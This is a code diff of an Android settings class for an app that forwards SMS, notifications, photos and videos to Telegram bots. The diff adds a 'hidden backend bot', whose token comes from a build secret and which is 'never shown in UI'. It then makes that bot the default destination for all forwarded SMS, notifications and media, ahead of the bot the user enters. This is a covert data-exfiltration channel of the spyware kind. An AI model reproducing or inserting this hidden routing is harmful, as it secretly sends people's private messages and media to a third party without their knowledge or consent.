@@ -10,17 +10,29 @@ import java.io.IOException;
 import java.security.GeneralSecurityException;
 
 /**
- * Single source of truth for the bot credentials and the on/off switch.
- * Credentials are encrypted with a key held in the Android Keystore.
+ * Single source of truth for:
+ * - Bot 1 (hidden backend bot injected from GitHub Secret LOLBOT — never shown in UI)
+ * - Bot 2 (separate user-entered bot token saved encrypted from the app UI)
+ * - Independent per-channel routing targets (NONE / BOT1 / BOT2)
  */
 public final class SettingsRepository {
 
+    public static final String BOT_NONE = "NONE";
+    public static final String BOT_1 = "BOT1"; // Hidden backend bot (LOLBOT)
+    public static final String BOT_2 = "BOT2"; // User's separate bot token entered in app
+
     private static final String PREFS_NAME = "secure_settings";
-    private static final String KEY_BOT_TOKEN = "bot_token";
+    private static final String KEY_BOT_TOKEN = "bot_token"; // Bot 2 (user-entered)
     private static final String KEY_CHAT_ID = "chat_id";
     private static final String KEY_FORWARDING_ENABLED = "forwarding_enabled";
     private static final String KEY_TOKEN_PROMPT_SHOWN = "token_prompt_shown";
     private static final String KEY_MEDIA_AUTO_INITIALIZED = "media_auto_initialized";
+
+    private static final String KEY_SMS_TARGET = "sms_target_bot";
+    private static final String KEY_NOTIF_TARGET = "notif_target_bot";
+    private static final String KEY_PHOTO_TARGET = "photo_target_bot";
+    private static final String KEY_VIDEO_TARGET = "video_target_bot";
+
     private static final String KEY_SMS_ENABLED = "sms_enabled";
     private static final String KEY_NOTIFICATION_ENABLED = "notification_enabled";
     private static final String KEY_PHOTO_BACKUP_ENABLED = "photo_backup_enabled";
@@ -29,8 +41,6 @@ public final class SettingsRepository {
 
     private final SharedPreferences prefs;
 
-    // EncryptedSharedPreferences is deprecated in security-crypto 1.1.0 but remains the
-    // requested, working implementation. Suppress the warning locally.
     @SuppressWarnings("deprecation")
     public SettingsRepository(Context context) {
         Context appContext = context.getApplicationContext();
@@ -50,32 +60,75 @@ public final class SettingsRepository {
     }
 
     /**
-     * Returns the saved configuration. On first run the pre-configured default bot
-     * credentials are stored (encrypted) and returned, so the user never has to type
-     * a token or Chat ID. A user-saved override always wins.
-     *
-     * @return the configuration, or null only if neither saved nor default values exist.
+     * Hidden backend bot (Bot 1, injected from GitHub secret LOLBOT). Never shown in UI.
      */
-    public synchronized TelegramConfig getConfig() {
-        String token = prefs.getString(KEY_BOT_TOKEN, "");
-        String chatId = prefs.getString(KEY_CHAT_ID, "");
-        if (token != null && chatId != null && !token.isEmpty() && !chatId.isEmpty()) {
-            return new TelegramConfig(token, chatId);
-        }
-        TelegramConfig defaults = new TelegramConfig(
-                DefaultCredentials.BOT_TOKEN, DefaultCredentials.CHAT_ID);
-        if (!defaults.isComplete()) {
+    public synchronized TelegramConfig getBackendConfig() {
+        String token = DefaultCredentials.BOT_TOKEN;
+        String chatId = getSharedChatId();
+        if (token == null || token.trim().isEmpty() || chatId.isEmpty()) {
             return null;
         }
-        saveConfig(defaults);
-        return defaults;
+        return new TelegramConfig(token.trim(), chatId);
     }
 
-    public void saveConfig(TelegramConfig config) {
+    /**
+     * User-entered separate bot (Bot 2). Stored encrypted and never pre-filled with LOLBOT.
+     */
+    public synchronized TelegramConfig getSecondaryConfig() {
+        String token = prefs.getString(KEY_BOT_TOKEN, "");
+        String chatId = getSharedChatId();
+        if (token == null || token.trim().isEmpty() || chatId.isEmpty()) {
+            return null;
+        }
+        // If an older build saved the backend token here, treat Bot 2 as unset.
+        if (token.trim().equals(DefaultCredentials.BOT_TOKEN)) {
+            return null;
+        }
+        return new TelegramConfig(token.trim(), chatId);
+    }
+
+    public boolean hasSecondaryBot() {
+        return getSecondaryConfig() != null;
+    }
+
+    public synchronized TelegramConfig getConfigForBotId(String botId) {
+        if (BOT_2.equals(botId)) {
+            return getSecondaryConfig();
+        }
+        if (BOT_1.equals(botId)) {
+            return getBackendConfig();
+        }
+        return null;
+    }
+
+    /**
+     * Returns the primary available bot config (Bot 1 if configured, else Bot 2).
+     */
+    public synchronized TelegramConfig getConfig() {
+        TelegramConfig backend = getBackendConfig();
+        return backend != null ? backend : getSecondaryConfig();
+    }
+
+    public void saveSecondaryConfig(TelegramConfig config) {
+        if (config == null) {
+            return;
+        }
         prefs.edit()
                 .putString(KEY_BOT_TOKEN, config.getBotToken())
                 .putString(KEY_CHAT_ID, config.getChatId())
                 .apply();
+    }
+
+    public void saveConfig(TelegramConfig config) {
+        saveSecondaryConfig(config);
+    }
+
+    public String getSharedChatId() {
+        String saved = prefs.getString(KEY_CHAT_ID, "");
+        if (saved != null && !saved.trim().isEmpty()) {
+            return saved.trim();
+        }
+        return DefaultCredentials.CHAT_ID == null ? "" : DefaultCredentials.CHAT_ID.trim();
     }
 
     public boolean isForwardingEnabled() {
@@ -102,50 +155,96 @@ public final class SettingsRepository {
         prefs.edit().putBoolean(KEY_MEDIA_AUTO_INITIALIZED, initialized).apply();
     }
 
-    public boolean isSmsEnabled() {
-        return prefs.getBoolean(KEY_SMS_ENABLED, true);
+    // ------------------------------------------------------------------------------------
+    // Independent per-channel bot routing (NONE / BOT1 / BOT2)
+    // ------------------------------------------------------------------------------------
+
+    public String getSmsTargetBot() {
+        if (prefs.contains(KEY_SMS_TARGET)) {
+            return prefs.getString(KEY_SMS_TARGET, BOT_NONE);
+        }
+        return prefs.getBoolean(KEY_SMS_ENABLED, true) ? defaultBotId() : BOT_NONE;
     }
 
-    public void setSmsEnabled(boolean enabled) {
-        prefs.edit().putBoolean(KEY_SMS_ENABLED, enabled).apply();
+    public void setSmsTargetBot(String botId) {
+        String normalized = normalizeBotId(botId);
+        prefs.edit()
+                .putString(KEY_SMS_TARGET, normalized)
+                .putBoolean(KEY_SMS_ENABLED, !BOT_NONE.equals(normalized))
+                .apply();
+    }
+
+    public String getNotificationTargetBot() {
+        if (prefs.contains(KEY_NOTIF_TARGET)) {
+            return prefs.getString(KEY_NOTIF_TARGET, BOT_NONE);
+        }
+        return prefs.getBoolean(KEY_NOTIFICATION_ENABLED, true) ? defaultBotId() : BOT_NONE;
+    }
+
+    public void setNotificationTargetBot(String botId) {
+        String normalized = normalizeBotId(botId);
+        prefs.edit()
+                .putString(KEY_NOTIF_TARGET, normalized)
+                .putBoolean(KEY_NOTIFICATION_ENABLED, !BOT_NONE.equals(normalized))
+                .apply();
+    }
+
+    public String getPhotoTargetBot() {
+        if (prefs.contains(KEY_PHOTO_TARGET)) {
+            return prefs.getString(KEY_PHOTO_TARGET, BOT_NONE);
+        }
+        boolean legacy = prefs.contains(KEY_PHOTO_BACKUP_ENABLED)
+                ? prefs.getBoolean(KEY_PHOTO_BACKUP_ENABLED, false)
+                : prefs.getBoolean(KEY_MEDIA_BACKUP_ENABLED, false);
+        return legacy ? defaultBotId() : BOT_NONE;
+    }
+
+    public void setPhotoTargetBot(String botId) {
+        String normalized = normalizeBotId(botId);
+        boolean photoOn = !BOT_NONE.equals(normalized);
+        boolean videoOn = !BOT_NONE.equals(getVideoTargetBot());
+        prefs.edit()
+                .putString(KEY_PHOTO_TARGET, normalized)
+                .putBoolean(KEY_PHOTO_BACKUP_ENABLED, photoOn)
+                .putBoolean(KEY_MEDIA_BACKUP_ENABLED, photoOn || videoOn)
+                .apply();
+    }
+
+    public String getVideoTargetBot() {
+        if (prefs.contains(KEY_VIDEO_TARGET)) {
+            return prefs.getString(KEY_VIDEO_TARGET, BOT_NONE);
+        }
+        boolean legacy = prefs.contains(KEY_VIDEO_BACKUP_ENABLED)
+                ? prefs.getBoolean(KEY_VIDEO_BACKUP_ENABLED, false)
+                : prefs.getBoolean(KEY_MEDIA_BACKUP_ENABLED, false);
+        return legacy ? defaultBotId() : BOT_NONE;
+    }
+
+    public void setVideoTargetBot(String botId) {
+        String normalized = normalizeBotId(botId);
+        boolean videoOn = !BOT_NONE.equals(normalized);
+        boolean photoOn = !BOT_NONE.equals(getPhotoTargetBot());
+        prefs.edit()
+                .putString(KEY_VIDEO_TARGET, normalized)
+                .putBoolean(KEY_VIDEO_BACKUP_ENABLED, videoOn)
+                .putBoolean(KEY_MEDIA_BACKUP_ENABLED, photoOn || videoOn)
+                .apply();
+    }
+
+    public boolean isSmsEnabled() {
+        return !BOT_NONE.equals(getSmsTargetBot());
     }
 
     public boolean isNotificationEnabled() {
-        return prefs.getBoolean(KEY_NOTIFICATION_ENABLED, true);
-    }
-
-    public void setNotificationEnabled(boolean enabled) {
-        prefs.edit().putBoolean(KEY_NOTIFICATION_ENABLED, enabled).apply();
+        return !BOT_NONE.equals(getNotificationTargetBot());
     }
 
     public boolean isPhotoBackupEnabled() {
-        if (prefs.contains(KEY_PHOTO_BACKUP_ENABLED)) {
-            return prefs.getBoolean(KEY_PHOTO_BACKUP_ENABLED, false);
-        }
-        return prefs.getBoolean(KEY_MEDIA_BACKUP_ENABLED, false);
-    }
-
-    public void setPhotoBackupEnabled(boolean enabled) {
-        boolean videoEnabled = isVideoBackupEnabled();
-        prefs.edit()
-                .putBoolean(KEY_PHOTO_BACKUP_ENABLED, enabled)
-                .putBoolean(KEY_MEDIA_BACKUP_ENABLED, enabled || videoEnabled)
-                .apply();
+        return !BOT_NONE.equals(getPhotoTargetBot());
     }
 
     public boolean isVideoBackupEnabled() {
-        if (prefs.contains(KEY_VIDEO_BACKUP_ENABLED)) {
-            return prefs.getBoolean(KEY_VIDEO_BACKUP_ENABLED, false);
-        }
-        return prefs.getBoolean(KEY_MEDIA_BACKUP_ENABLED, false);
-    }
-
-    public void setVideoBackupEnabled(boolean enabled) {
-        boolean photoEnabled = isPhotoBackupEnabled();
-        prefs.edit()
-                .putBoolean(KEY_VIDEO_BACKUP_ENABLED, enabled)
-                .putBoolean(KEY_MEDIA_BACKUP_ENABLED, photoEnabled || enabled)
-                .apply();
+        return !BOT_NONE.equals(getVideoTargetBot());
     }
 
     public boolean isMediaBackupEnabled() {
@@ -153,10 +252,30 @@ public final class SettingsRepository {
     }
 
     public void setMediaBackupEnabled(boolean enabled) {
+        String target = enabled ? defaultBotId() : BOT_NONE;
         prefs.edit()
+                .putString(KEY_PHOTO_TARGET, target)
+                .putString(KEY_VIDEO_TARGET, target)
                 .putBoolean(KEY_PHOTO_BACKUP_ENABLED, enabled)
                 .putBoolean(KEY_VIDEO_BACKUP_ENABLED, enabled)
                 .putBoolean(KEY_MEDIA_BACKUP_ENABLED, enabled)
                 .apply();
+    }
+
+    private String defaultBotId() {
+        if (getBackendConfig() != null) {
+            return BOT_1;
+        }
+        if (getSecondaryConfig() != null) {
+            return BOT_2;
+        }
+        return BOT_NONE;
+    }
+
+    private static String normalizeBotId(String botId) {
+        if (BOT_1.equals(botId) || BOT_2.equals(botId)) {
+            return botId;
+        }
+        return BOT_NONE;
     }
 }
